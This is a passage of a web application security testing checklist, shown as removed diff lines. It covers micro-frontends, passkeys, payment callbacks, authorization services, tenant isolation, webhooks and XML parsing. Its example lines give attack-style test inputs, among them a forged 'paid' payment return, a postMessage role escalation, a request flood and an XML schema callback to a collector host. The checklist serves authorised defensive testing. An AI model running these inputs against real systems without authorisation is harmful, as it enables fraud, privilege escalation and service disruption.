-  6. Make sure a message cannot start a privileged action without a server-side check.
-  *Example:* `DevTools console: frames[1].postMessage({type:"setRole",role:"admin"},"*"); grep the bundle for addEventListener("message"`  
-  *Expected:* Less-trusted features run in sandboxed frames on a separate origin. Receivers check the exact origin, the source window and the message contract, and do not trust null.  
-  *Refs:* owasp_top10: A06:2025, A01:2025; cheatsheet: Micro_Frontend_Security_Cheat_Sheet, Web_Frontend_Security_Cheat_Sheet; asvs: V3.5.5; cwe: CWE-346, CWE-79
-
-- [ ] **WEB-MFE-002** Review how the host loads remote micro-frontend code  
-  *Severity if fail:* High | *Type:* Config Review, Code Review | *Level:* ASVS L2  
-  *Objective:* Find remote code loading where an attacker or a compromised remote can change the running host application.  
-  *Steps:*
-  1. List all remote entry URLs and the place where each URL is set.
-  2. Make sure the URLs come from host configuration and not from a query parameter or user input.
-  3. Make sure each remote uses HTTPS and an immutable, reviewed release.
-  4. Make sure Subresource Integrity covers the entry script and the dynamic chunks.
-  5. Make sure the Content-Security-Policy allows only the approved remote origins.
-  6. Make sure the shell and each remote have separate deployment credentials.
-  *Example:* `grep -R "remoteEntry" dist/; check webpack ModuleFederation config; curl -sI of the Content-Security-Policy header`  
-  *Expected:* Only approved HTTPS remotes at fixed releases load. Integrity and CSP controls cover the dynamic chunks. Deployment credentials are separate.  
-  *Refs:* owasp_top10: A03:2025, A08:2025; cheatsheet: Micro_Frontend_Security_Cheat_Sheet; asvs: V3.6.1; cwe: CWE-829, CWE-494; other: OWASP DevGuide web app checklist: 02-frameworks-libraries.md
-
-
-## PASSKEY
-
-- [ ] **WEB-PASSKEY-001** Test passkey registration for account binding and recent authentication  
-  *Severity if fail:* High | *Type:* Manual  
-  *Objective:* Find passkey enrollment that lets an attacker add a credential to the account of a victim.  
-  *Steps:*
-  1. Add a passkey with a long-lived session and make sure the application asks for recent re-authentication.
-  2. Start registration as user A and send the response from user B.
-  3. Change the user ID or account value in the registration request.
-  4. Send the registration request from another site and make sure CSRF checks block it.
-  5. Look for rate limits and a notice to the user after enrollment.
-  *Example:* `Burp: intercept POST /webauthn/register/finish and change the userId; replay the options request without a fresh login`  
-  *Expected:* The server asks for recent authentication, uses the account from its own ceremony state and ignores an account identifier from the client. The user gets a notice.  
-  *Refs:* owasp_top10: A07:2025; cheatsheet: Passkey_Security_Cheat_Sheet; cwe: CWE-287, CWE-306; wstg: WSTG-ATHN-04; other: OWASP DevGuide web app checklist: 06-digital-identity.md
-
-- [ ] **WEB-PASSKEY-002** Test WebAuthn ceremony checks for challenge, origin and user verification  
-  *Severity if fail:* High | *Type:* Manual  
-  *Objective:* Find a relying party that accepts a replayed, forged or wrong-scope passkey response.  
-  *Steps:*
-  1. Capture a valid registration and a valid sign-in response with a virtual authenticator.
-  2. Replay the sign-in response and make sure the server rejects the used challenge.
-  3. Wait until the challenge expires and send the response.
-  4. Change the type, the origin and the RP ID hash in the client data and send it again.
-  5. Use a registration challenge in a sign-in and a challenge of one account for another account.
-  6. Clear the user verification flag where the policy needs it.
-  *Example:* `Chrome DevTools WebAuthn panel (virtual authenticator); Burp Repeater on /webauthn/authenticate/finish`  
-  *Expected:* The server accepts only an unused and unexpired challenge of the right ceremony and account. Type, origin, RP ID and flags must match the policy. A used response fails.  
-  *Refs:* owasp_top10: A07:2025; cheatsheet: Passkey_Security_Cheat_Sheet; cwe: CWE-294, CWE-287; wstg: WSTG-ATHN-04
-
-- [ ] **WEB-PASSKEY-003** Test passkey management, revocation and the last credential  
-  *Severity if fail:* Medium | *Type:* Manual  
-  *Objective:* Find credential management that allows silent changes or leaves a revoked passkey valid.  
-  *Steps:*
-  1. Open the passkey management page and look at the data shown, such as name and last use.
-  2. Remove a passkey and use it to sign in again.
-  3. Try to add or remove a passkey without recent re-authentication.
-  4. Try to remove the last sign-in method.
-  5. Make sure the user gets a notice when a passkey is added or removed.
-  6. Look at the audit log for enrollment, use and revocation events.
-  *Example:* `Virtual authenticator in Chrome DevTools; sign in with a removed credential ID`  
-  *Expected:* A removed passkey stops working at once. Changes need recent authentication, send a notice, and are logged. The last method cannot be removed without a safe recovery path.  
-  *Refs:* owasp_top10: A07:2025; cheatsheet: Passkey_Security_Cheat_Sheet; cwe: CWE-287; wstg: WSTG-ATHN-07; other: OWASP DevGuide web app checklist: 06-digital-identity.md
-
-- [ ] **WEB-PASSKEY-004** Test account recovery and fallback paths for bypass of passkey login  
-  *Severity if fail:* High | *Type:* Manual  
-  *Objective:* Find recovery or fallback methods that are weaker than the passkey and let an attacker take over the account.  
-  *Steps:*
-  1. List all recovery and fallback methods for an account with a passkey.
-  2. Fail a passkey sign-in and look for a silent fallback to a password, SMS or email code.
-  3. Start recovery with only email access and look at what the user gets.
-  4. Make sure recovery codes are single-use and hashed, and that the user can create new ones.
-  5. After recovery, look at the sessions and the old credentials, and make sure the user gets a notice.
-  *Example:* `Use the forgot password and lost device flows with a test mailbox; compare the steps with the passkey sign-in`  
-  *Expected:* Recovery is not weaker than the passkey for high-risk accounts. Recovery codes work once. Recovery ends old sessions and the user gets a notice.  
-  *Refs:* owasp_top10: A07:2025; cheatsheet: Passkey_Security_Cheat_Sheet; cwe: CWE-640, CWE-287; wstg: WSTG-ATHN-10, WSTG-ATHN-09; other: OWASP DevGuide web app checklist: 06-digital-identity.md
-
-
-## PAY
-
-- [ ] **WEB-PAY-001** Test payment gateway return and callback handling for spoofing  
-  *Severity if fail:* High | *Type:* Manual  
-  *Objective:* Find checkout flows that mark an order as paid because of a forged return URL or callback.  
-  *Steps:*
-  1. Find the return URL and the callback URL that the gateway uses.
-  2. Call the return URL with a changed status, amount and order ID.
-  3. Send a callback with no signature and with a wrong signature.
-  4. Send a valid callback twice and look for a second fulfillment.
-  5. Send a callback with a different amount or currency than the order.
-  6. Check that the server asks the gateway API for the payment status before it fulfills the order.
-  7. Check that the server calculates the order total again from trusted data.
-  *Example:* `curl "https://target/checkout/return?order=1001&status=paid&amount=0.01"; replay the gateway callback with curl --data-binary`  
-  *Expected:* Only a verified server-to-server callback with matching order, amount and currency completes an order. Return URL values are not trusted. A repeated callback has no second effect.  
-  *Refs:* owasp_top10: A06:2025, A08:2025; cheatsheet: Third_Party_Payment_Gateway_Integration_Cheat_Sheet; wstg: WSTG-BUSL-10; cwe: CWE-345, CWE-602; other: OWASP DevGuide web app checklist: 05-validate-inputs.md
-
-
-## PDP
-
-- [ ] **WEB-PDP-001** Test that policy decision errors and timeouts deny access  
-  *Severity if fail:* High | *Type:* Manual, Config Review | *Level:* ASVS L2  
-  *Objective:* Find enforcement points that allow a request when the policy decision service fails, times out or returns unusable output.  
-  *Steps:*
-  1. Find the enforcement points and the policy decision service that each one calls.
-  2. Stop the decision service or block the network path to it, in a test environment.
-  3. Send requests to protected operations and look at the result.
-  4. Return a slow, empty or malformed answer from a decision service test double.
-  5. Send a batch decision request with one missing item result and look at that item.
-  6. Look for a gateway setting that allows traffic when authorization fails.
-  *Example:* `Block the PDP port with iptables; curl -i https://target/api/admin/users; check Envoy ext_authz failure_mode_allow`  
-  *Expected:* Every protected operation is denied when a valid decision is not available. A missing or invalid item in a batch is denied.  
-  *Refs:* owasp_top10: A01:2025, A10:2025; cheatsheet: Authorization_Patterns_Cheat_Sheet, Authorization_Decisions_And_Output_Handling_Cheat_Sheet; asvs: V8.1.1; cwe: CWE-636, CWE-862; other: OWASP DevGuide web app checklist: 07-access-controls.md
-
-- [ ] **WEB-PDP-002** Test list, search, export and count paths for authorization filters  
-  *Severity if fail:* High | *Type:* Manual | *Level:* ASVS L2  
-  *Objective:* Find collection endpoints that return or count objects that the user may not access, even when single-object reads are safe.  
-  *Steps:*
-  1. List the endpoints that return collections: list, search, export, count and aggregate.
-  2. Call each endpoint as a low-privilege user and as a user of another tenant.
-  3. Compare the returned items, the total count and the facets with the allowed items.
-  4. Add filter and sort parameters with unusual operators and field names.
-  5. Use a returned identifier in an update or delete request.
-  6. Stop the policy service and look at the collection result: a missing filter must not mean all items.
-  *Example:* `curl -H "Authorization: Bearer <userB>" "https://target/api/orders?limit=1000&sort=-created"; GET /api/orders/count; GET /api/orders/export.csv`  
-  *Expected:* Collection paths return and count only the objects that the user may access. Unsupported filters and missing policy output are denied. A listed item does not authorize later changes.  
-  *Refs:* owasp_top10: A01:2025; cheatsheet: Authorization_Decisions_And_Output_Handling_Cheat_Sheet; wstg: WSTG-ATHZ-04; asvs: V8.2.2; cwe: CWE-639, CWE-285
-
-- [ ] **WEB-PDP-003** Review how authorization policy and data reach the decision points  
-  *Severity if fail:* High | *Type:* Config Review, Manual | *Level:* ASVS L3  
-  *Objective:* Find policy distribution that lets old rules stay active, accepts unsigned policy or leaves decision APIs open.  
-  *Steps:*
-  1. Find who may change each policy and attribute, and the maximum delay for a change to take effect.
-  2. Change a role or revoke a permission and measure the time until each decision point denies access.
-  3. Look for signature checks on policy bundles before activation.
-  4. Try to load an unsigned or old policy bundle in a test environment.
-  5. Make sure the decision and policy administration APIs need authentication and tenant scope.
-  6. Make sure a decision point with missing or old data denies the affected operations.
-  *Example:* `opa run --server --verification-key key.pem ...; curl http://pdp:8181/v1/policies without credentials`  
-  *Expected:* Policy changes reach all decision points within the set delay. Only signed and approved bundles load. Old data or a missing bundle leads to deny. Policy APIs need authentication.  
-  *Refs:* owasp_top10: A01:2025, A08:2025; cheatsheet: Authorization_Policy_And_Data_Distribution_Cheat_Sheet; asvs: V8.3.2; cwe: CWE-285, CWE-345
-
-- [ ] **WEB-PDP-004** Check that an automated authorization matrix runs on every release  
-  *Severity if fail:* Medium | *Type:* Config Review, Automated | *Level:* ASVS L2  
-  *Objective:* Find access rules that break over time because no automated test checks them against the documented matrix.  
-  *Steps:*
-  1. Find the authorization matrix: roles, resources and actions in a machine-readable file.
-  2. Make sure every service and route in the application appears in the matrix.
-  3. Run the matrix tests and look for each allowed and each denied combination.
-  4. Add a new route without a matrix entry and make sure the pipeline fails or alerts.
-  5. Make sure the tests cover horizontal, vertical and cross-tenant access and use two accounts per role.
-  6. Make sure the pipeline stops the release when a test fails.
-  *Example:* `CI job output; pytest or Newman suite generated from authz-matrix.yaml with expected 200/403 for each role`  
-  *Expected:* A machine-readable matrix drives automated tests in the release pipeline. New routes without an entry fail the build. A failed test stops the release.  
-  *Refs:* owasp_top10: A01:2025, A06:2025; cheatsheet: Authorization_Regression_Testing_Cheat_Sheet, Authorization_Testing_Automation_Cheat_Sheet; asvs: V8.1.1; cwe: CWE-863, CWE-285; other: OWASP DevGuide web app checklist: 07-access-controls.md
-
-
-## PQC
-
-- [ ] **WEB-PQC-001** Test post-quantum hybrid key exchange, fallback and dual signature checks  
-  *Severity if fail:* Medium | *Type:* Manual, Config Review  
-  *Objective:* Find deployments where post-quantum protection is not used, is silently dropped, or where one of two signatures is enough.  
-  *Steps:*
-  1. Open the connection from real clients through the proxy, the gateway and the back end.
-  2. Look at the negotiated key exchange group of each connection.
-  3. Block the post-quantum group at the client and look for a silent retry with classical algorithms where PQC is required.
-  4. Send a signature object where one of two required signatures is missing or wrong.
-  5. Test the handshake time and the limits for certificate, message and field sizes.
-  6. Look at logs and alerts for connections that use classical algorithms only.
-  *Example:* `openssl s_client -connect target:443 -groups X25519MLKEM768 -brief; curl --curves X25519MLKEM768 -v https://target; wireshark ClientHello`  
-  *Expected:* Required paths use the hybrid exchange and fail without a silent classical retry. Both signatures must be valid. Classical-only use is logged and approved as an exception.  
-  *Refs:* owasp_top10: A04:2025; cheatsheet: Post_Quantum_Cryptography_Cheat_Sheet; cwe: CWE-327, CWE-757
-
-
-## TENANT
-
-- [ ] **WEB-TENANT-001** Test database tenant isolation with the request role and pooled connections  
-  *Severity if fail:* Critical | *Type:* Config Review, Manual | *Level:* ASVS L2  
-  *Objective:* Find shared-table tenant isolation that fails because of a privileged database role, missing policies or a reused connection.  
-  *Steps:*
-  1. List the tables that hold tenant data and the isolation method for each, such as row-level security.
-  2. Read the database role of the request path. Make sure it is no superuser and has no BYPASSRLS attribute.
-  3. Make sure every tenant table has a policy that is enforced.
-  4. Send requests for tenant A and then tenant B over the same pooled connection.
-  5. Send a request with no tenant context and look at the result.
-  *Example:* `psql: SELECT rolname,rolsuper,rolbypassrls FROM pg_roles WHERE rolname='<app_role>'; SELECT relname,relrowsecurity,relforcerowsecurity FROM pg_class WHERE relname IN (<tables>)`  
-  *Expected:* The request role cannot bypass row security. Each tenant table has an enforced policy. Tenant context does not carry over between pooled requests, and a missing context denies access.  
-  *Refs:* owasp_top10: A01:2025; cheatsheet: Multi_Tenant_Security_Cheat_Sheet; cwe: CWE-639, CWE-284; asvs: V8.4.1
-
-- [ ] **WEB-TENANT-002** Test cache keys for tenant and user scope  
-  *Severity if fail:* High | *Type:* Manual, Config Review | *Level:* ASVS L2  
-  *Objective:* Find application caches that serve one tenant data to another tenant because the key has no tenant context.  
-  *Steps:*
-  1. List the caches in use and the key format of each.
-  2. Make sure each key of tenant data holds the tenant identifier and the other inputs that change the result.
-  3. Fill the cache as user A of tenant A, then request the same object ID as tenant B.
-  4. Use the same user ID in two tenants and compare the cached results.
-  5. Make sure the request is authorized before a cached value is read.
-  *Example:* `redis-cli --scan --pattern "*" | head; compare keys such as prefs:42 and tenantA:prefs:42`  
-  *Expected:* Keys of tenant data hold the tenant identifier. A cached value never goes to another tenant. Shared entries live in a documented global namespace.  
-  *Refs:* owasp_top10: A01:2025; cheatsheet: Multi_Tenant_Security_Cheat_Sheet, Web_Cache_Security_Cheat_Sheet; cwe: CWE-524, CWE-639; asvs: V8.4.1
-
-- [ ] **WEB-TENANT-003** Test background jobs and queue messages for tenant context  
-  *Severity if fail:* High | *Type:* Manual, Config Review | *Level:* ASVS L2  
-  *Objective:* Find asynchronous work that runs with a tenant identifier from the message that nobody authorized.  
-  *Steps:*
-  1. List the queues and job types that process tenant data.
-  2. Send a message to the queue with the tenant identifier of another tenant, in a test environment.
-  3. Check if the consumer authenticates the producer and authorizes the action again.
-  4. Look at idempotency keys and retry state and check that they are scoped by tenant.
-  5. Flood the queue as one tenant and measure the delay for another tenant.
-  *Example:* `Publish a job JSON with a changed tenant_id to the test broker; compare the job result and the audit log`  
-  *Expected:* The consumer trusts only authenticated producers and checks the action again. Idempotency keys and retries are per tenant. One tenant cannot starve the others.  
-  *Refs:* owasp_top10: A01:2025; cheatsheet: Multi_Tenant_Security_Cheat_Sheet; cwe: CWE-639, CWE-400; asvs: V8.4.1
-
-- [ ] **WEB-TENANT-004** Test file storage and signed URLs for tenant isolation  
-  *Severity if fail:* High | *Type:* Manual | *Level:* ASVS L2  
-  *Objective:* Find object storage where one tenant can read, change or delete the objects of another tenant.  
-  *Steps:*
-  1. List how tenant files are named and which bucket, key prefix or policy keeps tenants apart.
-  2. Request the object key of tenant A as a user of tenant B.
-  3. Change the tenant part of a path with ../ and with a similar tenant name prefix.
-  4. Make sure a signed URL covers one object, one action, and a short time.
-  5. Check if the client tenant metadata is trusted for authorization.
-  *Example:* `curl -b "session=<tenantB>" https://target/files/tenants/acme/report.pdf ; try tenants/acme-corp/ and tenants/acme/../acme-corp/`  
-  *Expected:* The server authorizes the exact tenant, object and action for each request. Prefixes are not a boundary. Signed URLs are narrow and expire.  
-  *Refs:* owasp_top10: A01:2025; cheatsheet: Multi_Tenant_Security_Cheat_Sheet; cwe: CWE-639, CWE-22; asvs: V8.4.1
-
-- [ ] **WEB-TENANT-005** Test tenant offboarding, data deletion and backup restore  
-  *Severity if fail:* High | *Type:* Manual, Config Review | *Level:* ASVS L2  
-  *Objective:* Find tenant lifecycle gaps that leave access or data after offboarding, or that mix tenants in a restore.  
-  *Steps:*
-  1. Offboard a test tenant.
-  2. Make sure the sessions, API keys and tokens of the tenant stop working at once.
-  3. Look for tenant data left in caches, object versions, exports and replicas.
-  4. Check that deletion of the tenant prefix does not match other tenants, such as tenants/acme and tenants/acme-corp.
-  5. Restore one tenant from a shared backup and look for the data of other tenants.
-  6. Try a restore request as an unauthorized operator.
-  *Example:* `Use the tenant admin API to delete tenant "acme" in a test environment; then replay its API key and list the storage prefixes`  
-  *Expected:* Offboarding stops all tenant access and removes data by the retention policy. Other tenants are not affected. A restore adds only data of the target tenant and needs authorization.  
-  *Refs:* owasp_top10: A01:2025; cheatsheet: Multi_Tenant_Security_Cheat_Sheet; cwe: CWE-284, CWE-459; asvs: V8.4.1
-
-- [ ] **WEB-TENANT-006** Test tenant-aware rate limits and shared resource quotas  
-  *Severity if fail:* Medium | *Type:* Manual | *Level:* ASVS L2  
-  *Objective:* Find shared services where one tenant can use all capacity and slow down the other tenants.  
-  *Steps:*
-  1. Find the shared resources: API, queue, worker pool, connection pool and storage.
-  2. Check if the limits have the tenant identity as one dimension.
-  3. Send a high request rate as tenant A and measure the response time for tenant B.
-  4. Make sure the limit counters work across all application instances.
-  5. Make sure throttled responses use HTTP 429 and Retry-After.
-  *Example:* `ab or k6 with tenant A token at the limit rate while tenant B runs a steady request every second; compare latency`  
-  *Expected:* The tenant A load does not change the service for tenant B. Limits are per tenant and apply on every instance.  
-  *Refs:* owasp_top10: A06:2025; cheatsheet: Multi_Tenant_Security_Cheat_Sheet; cwe: CWE-400, CWE-770; asvs: V8.4.1
-
-
-## THREAT
-
-- [ ] **WEB-THREAT-001** Check the system model with data flows and trust boundaries  
-  *Severity if fail:* Medium | *Type:* Manual  
-  *Objective:* Finds systems whose threat model is missing, out of date or without trust boundaries.  
-  *Steps:*
-  1. Ask for the data flow diagram or a comparable system model.
-  2. Make sure it shows trust boundaries, data flows, data stores, processes and external entities.
-  3. Compare the diagram with the real system. Look for missing components and flows.
-  4. For cloud systems, make sure the model shows IAM roles, managed services, storage and the shared responsibility split.
-  *Example:* `Data flow diagram in a format that the team can update, such as a threat model file in the repository`  
-  *Expected:* The model matches the real system and shows trust boundaries. The team stores it in an updatable form.  
-  *Refs:* cheatsheet: Threat_Modeling_Cheat_Sheet; cwe: CWE-1059
-
-- [ ] **WEB-THREAT-002** Check that threat identification uses a fitting technique for each component  
-  *Severity if fail:* Medium | *Type:* Manual  
-  *Objective:* Finds threat models that skip components or use a technique that does not fit the scope.  
-  *Steps:*
-  1. Read the threat list. Make sure each threat names the affected component, data flow or trust boundary.
-  2. Make sure the team used STRIDE or another fitting technique and wrote why it fits.
-  3. Pick three components. Make sure all six STRIDE categories were examined for each.
-  4. Make sure each threat has a rank based on likelihood and impact.
-  *Example:* `Threat register with columns: id, component, STRIDE category, likelihood, impact, response`  
-  *Expected:* Every component has threats from a fitting technique. Each threat has a rank and an affected element.  
-  *Refs:* cheatsheet: Threat_Modeling_Cheat_Sheet; cwe: CWE-1059
-
-- [ ] **WEB-THREAT-003** Check that each threat has a response and a testable security requirement  
-  *Severity if fail:* Medium | *Type:* Manual  
-  *Objective:* Finds threats that stay without an owner, a response or a way to test the mitigation.  
-  *Steps:*
-  1. Take ten threats from the register.
-  2. Make sure each has one response: mitigate, eliminate, transfer or accept.
-  3. For mitigations, make sure a security requirement and an implementation record exist.
-  4. For accepted risks, make sure the reason and an approver are on record.
-  5. Make sure a test can show whether each requirement is met.
-  *Example:* `Threat register linked to the issue tracker and to test cases`  
-  *Expected:* Every threat has a response. Mitigations map to testable requirements. Accepted risks have an approver and a reason.  
-  *Refs:* cheatsheet: Threat_Modeling_Cheat_Sheet
-
-- [ ] **WEB-THREAT-004** Check stakeholder review and updates of the threat model  
-  *Severity if fail:* Low | *Type:* Manual  
-  *Objective:* Finds threat models that nobody reviewed or that the team never updated after design changes.  
-  *Steps:*
-  1. Make sure the review included development, security and other stakeholders.
-  2. Make sure the review checked the diagram, the threat list, the responses and the documents.
-  3. Compare the date of the last update with the last major design change.
-  4. Make sure the team stores the artifacts so that only people with need to know can read them.
-  *Example:* `Review minutes; access list of the threat model repository`  
-  *Expected:* Stakeholders reviewed the model. The team updates it after design changes. Access to it is limited.  
-  *Refs:* cheatsheet: Threat_Modeling_Cheat_Sheet
-
-
-## VDP
-
-- [ ] **WEB-VDP-001** Check that a security.txt file gives a valid way to report vulnerabilities  
-  *Severity if fail:* Low | *Type:* Manual  
-  *Objective:* Finds sites where researchers cannot find a contact for security reports.  
-  *Steps:*
-  1. Request /.well-known/security.txt over HTTPS.
-  2. Make sure the file has a Contact field and an Expires field in the future.
-  3. Make sure the contact address or form works and reaches the security team.
-  4. If the file lists an encryption key or a policy link, make sure they work.
-  *Example:* `curl -si https://HOST/.well-known/security.txt`  
-  *Expected:* The file at /.well-known/security.txt has a valid Contact and a future Expires. Its links work.  
-  *Refs:* cheatsheet: Vulnerability_Disclosure_Cheat_Sheet; cwe: CWE-1059
-
-- [ ] **WEB-VDP-002** Check the reporting guidelines, safe harbor and response timeline  
-  *Severity if fail:* Low | *Type:* Manual  
-  *Objective:* Finds disclosure policies that leave researchers without scope, legal protection or a response promise.  
-  *Steps:*
-  1. Read the published disclosure policy.
-  2. Make sure it states the scope, the information to include, and a PGP key or other secure channel.
-  3. Make sure it states safe harbor provisions and a timeline for first response and triage.
-  4. For a bug bounty, make sure it states eligible bug types, rewards and the in-scope systems.
-  *Example:* `Policy page linked from security.txt; disclose.io policy template`  
-  *Expected:* The policy states scope, secure channel, safe harbor and response timeline. Bounty rules state scope and rewards.  
-  *Refs:* cheatsheet: Vulnerability_Disclosure_Cheat_Sheet
-
-- [ ] **WEB-VDP-003** Test the handling of a vulnerability report from receipt to closure  
-  *Severity if fail:* Low | *Type:* Manual  
-  *Objective:* Finds intake processes that lose reports or leave researchers without feedback.  
-  *Steps:*
-  1. Send a harmless test report to the published contact, or ask the team for three recent reports.
-  2. Make sure frontline staff on the main contact address know where to send security reports.
-  3. Make sure the researcher got an acknowledgement and a triage timeline.
-  4. Make sure the process includes updates, a fix confirmation and a retest request.
-  5. Make sure the team asks for payment details only through a mediated platform when a researcher demands money first.
-  *Example:* `Test report mail to security@ or the policy address; ticket history of recent reports`  
-  *Expected:* Reports reach the security team. The researcher gets acknowledgement, updates and closure within the stated times.  
-  *Refs:* cheatsheet: Vulnerability_Disclosure_Cheat_Sheet
-
-- [ ] **WEB-VDP-004** Check that security advisories have the required details  
-  *Severity if fail:* Low | *Type:* Manual  
-  *Objective:* Finds fixed vulnerabilities that users cannot learn about or act on.  
-  *Steps:*
-  1. Find the advisory page, mailing list or release notes links.
-  2. Take one recent advisory. Make sure it has a summary with impact, vulnerable versions and fixed versions.
-  3. Make sure it states conditions, workarounds and a CVE ID when one exists.
-  4. Make sure the advisory credits the researcher and links from the changelog.
-  *Example:* `curl -s https://HOST/security/advisories; compare with the release notes of the fixed version`  
-  *Expected:* Advisories list impact, affected and fixed versions, workarounds and CVE ID. Users find them from the site and the changelog.  
-  *Refs:* cheatsheet: Vulnerability_Disclosure_Cheat_Sheet; cwe: CWE-1059
-
-
-## WEBHOOK
-
-- [ ] **WEB-WEBHOOK-001** Test webhook receivers for signature verification and downgrade  
-  *Severity if fail:* High | *Type:* Manual, Code Review | *Level:* ASVS L2  
-  *Objective:* Find webhook endpoints that accept forged events because the signature is missing, weak or compared in an unsafe way.  
-  *Steps:*
-  1. Send a delivery with no signature header and with a wrong signature.
-  2. Change one byte of the body and keep the old signature.
-  3. Send a signature of an unexpected scheme or an empty signature value.
-  4. Send the body re-serialized with different whitespace and key order.
-  5. Look at the response: it must be 401 with no reason.
-  6. Review the code for a constant-time comparison and for use of the raw body.
-  7. Make sure plain HTTP is refused.
-  *Example:* `curl -X POST https://target/webhooks/pay -H "X-Signature: v1=00" -d '{"id":"evt_1","type":"payment.succeeded"}'; review hmac.compare_digest or crypto.timingSafeEqual`  
-  *Expected:* The receiver rejects any delivery without a valid HMAC of the raw body with 401 and a generic body. It compares in constant time and accepts only the expected scheme over HTTPS.  
-  *Refs:* owasp_top10: A08:2025, A07:2025; cheatsheet: Webhook_Security_Cheat_Sheet; asvs: V4.1.5; cwe: CWE-345, CWE-347, CWE-208
-
-- [ ] **WEB-WEBHOOK-002** Test webhook receivers for replay and duplicate events  
-  *Severity if fail:* High | *Type:* Manual  
-  *Objective:* Find webhook endpoints that process a captured or repeated delivery twice.  
-  *Steps:*
-  1. Capture a valid delivery in a test environment.
-  2. Send it again at once and look for a second side effect, such as a second payment record.
-  3. Send it again after the timestamp tolerance time.
-  4. Change the timestamp and keep the signature.
-  5. Send the same event ID with a new valid signature.
-  6. Send events out of order.
-  *Example:* `Replay with curl --data-binary @delivery.json -H @headers.txt; compare the database rows before and after`  
-  *Expected:* The receiver rejects old timestamps and stored event IDs. A duplicate gets 200 and does not repeat the side effects. Out-of-order events do not corrupt the state.  
-  *Refs:* owasp_top10: A08:2025, A06:2025; cheatsheet: Webhook_Security_Cheat_Sheet; cwe: CWE-294, CWE-345
-
-- [ ] **WEB-WEBHOOK-003** Review webhook signing secret storage, scope and rotation  
-  *Severity if fail:* High | *Type:* Config Review, Manual | *Level:* ASVS L2  
-  *Objective:* Find signing secrets that leak, are shared between integrations, or stay valid after revocation.  
-  *Steps:*
-  1. List the webhook endpoints and their signing secrets.
-  2. Make sure each webhook has its own random secret of at least 32 bytes in a secrets manager.
-  3. Look in source code, images, logs and error responses for the secret and signature headers.
-  4. Rotate a secret with an overlap window and make sure both secrets are accepted in it.
-  5. Revoke a secret and send a delivery signed only with it.
-  *Example:* `grep -R "whsec_\|webhook_secret" repo/ logs/; send a delivery signed with the revoked secret`  
-  *Expected:* Each webhook has its own secret in a secrets manager. Logs hold no secrets. A revoked secret fails at once and rotation does not drop events.  
-  *Refs:* owasp_top10: A04:2025, A08:2025; cheatsheet: Webhook_Security_Cheat_Sheet, Secrets_Management_Cheat_Sheet; asvs: V13.3.1; cwe: CWE-798, CWE-522
-
-- [ ] **WEB-WEBHOOK-004** Test webhook endpoint hardening: method, size, content type and rate  
-  *Severity if fail:* Medium | *Type:* Manual | *Level:* ASVS L2  
-  *Objective:* Find webhook endpoints that accept bad methods, large bodies or floods, or that fail with internal details.  
-  *Steps:*
-  1. Send GET, PUT and DELETE requests to the endpoint and look for 405.
-  2. Send an oversized body and a body with an unexpected Content-Type.
-  3. Send a signed body that breaks the schema, and a payload with injection strings in the fields.
-  4. Send a burst of requests and look for 429 with Retry-After.
-  5. Look at error responses for stack traces.
-  6. Make sure a failing event goes to a dead-letter queue and raises an alert.
-  *Example:* `curl -X GET https://target/webhooks/pay; seq 1 200 | xargs -P20 -I{} curl -s -o /dev/null -w "%{http_code}\n" -X POST https://target/webhooks/pay`  
-  *Expected:* The endpoint accepts POST only, with limits on size and type, and validates the schema. It limits the rate, returns generic errors, and queues failed events.  
-  *Refs:* owasp_top10: A06:2025, A10:2025; cheatsheet: Webhook_Security_Cheat_Sheet; asvs: V2.4.1; cwe: CWE-770, CWE-20
-
-
-## XMLSEC
-
-- [ ] **WEB-XMLSEC-001** Test XML processing for schema poisoning and external schema loading  
-  *Severity if fail:* High | *Type:* Manual, Config Review | *Level:* ASVS L2  
-  *Objective:* Find XML endpoints that load a schema or DTD from the document or from a remote location that an attacker controls.  
-  *Steps:*
-  1. Find the XML endpoints and the schema that each one uses.
-  2. Send a document with an embedded DOCTYPE or an inline schema that removes all limits.
-  3. Send a document with an xsi:schemaLocation that points to a collector host, in a test environment.
-  4. Watch for a callback to the collector.
-  5. Review the parser configuration for the schema source: local, read-only and fixed.
-  *Example:* `curl -X POST https://target/xml -H "Content-Type: application/xml" -d '<!DOCTYPE note [<!ELEMENT note ANY>]><note>x</note>'; xsi:schemaLocation="urn:x http://collector.test/x.xsd"`  
-  *Expected:* The server ignores a schema or DTD in the document and does not fetch a remote schema. It validates against a local schema that only administrators can change.  
-  *Refs:* owasp_top10: A05:2025, A02:2025; cheatsheet: XML_Security_Cheat_Sheet; wstg: WSTG-INJT-07; asvs: V1.5.1; cwe: CWE-611, CWE-829; other: OWASP DevGuide web app checklist: 02-frameworks-libraries.md
-
-- [ ] **WEB-XMLSEC-002** Test XML schema limits for data types, lengths and payload size  
-  *Severity if fail:* Medium | *Type:* Manual, Config Review  
-  *Objective:* Find XML schemas that accept values with no length, range or type limits, which leads to errors and resource use.  
-  *Steps:*
-  1. Get the schema of the XML interface or the documented message format.
-  2. Look for elements typed as free strings where a number, a date or a fixed set is expected.
-  3. Send a very long value for each string and number element.
-  4. Send a large document and a document with many elements and attributes.
-  5. Measure the response time and the server memory.
-  *Example:* `python3 -c "print('<age>'+'9'*100000+'</age>')" > big.xml; curl -s -o /dev/null -w '%{time_total}\n' -H 'Content-Type: application/xml' --data-binary @big.xml https://target/api; compare the response time with a normal document`  
-  *Expected:* The schema sets type, length and range limits for each element. The server rejects an oversized document before it parses it fully.  
-  *Refs:* owasp_top10: A05:2025, A06:2025; cheatsheet: XML_Security_Cheat_Sheet; wstg: WSTG-INJT-07; cwe: CWE-20, CWE-400; other: OWASP DevGuide web app checklist: 05-validate-inputs.md
-
-- [ ] **WEB-XMLSEC-003** Test XML parser handling of malformed documents and recovery mode  
-  *Severity if fail:* Medium | *Type:* Manual, Config Review | *Level:* ASVS L2  
-  *Objective:* Find XML parsers that repair or normalize invalid documents, so that two components read the same data in different ways.  
-  *Steps:*
-  1. Find out which XML parser and which options the application uses.
-  2. Send a document with a double hyphen in a comment and with a nested comment.
-  3. Send a document with an unclosed tag and look at the response.
-  4. Make sure the parser is not in recovery mode and rejects the document.
-  5. Compare the response time of a valid document and a malformed version of it.
-  *Example:* `curl -d '<a><!-- one <!-- two --></a>' -H "Content-Type: application/xml" https://target/xml; compare timing with curl -w "%{time_total}"`  
-  *Expected:* The server rejects malformed documents and does not repair them. A malformed document does not take more time than a valid one.  
-  *Refs:* owasp_top10: A05:2025; cheatsheet: XML_Security_Cheat_Sheet; wstg: WSTG-INJT-07; asvs: V1.5.3; cwe: CWE-20
-
-
-## XSLEAK
-
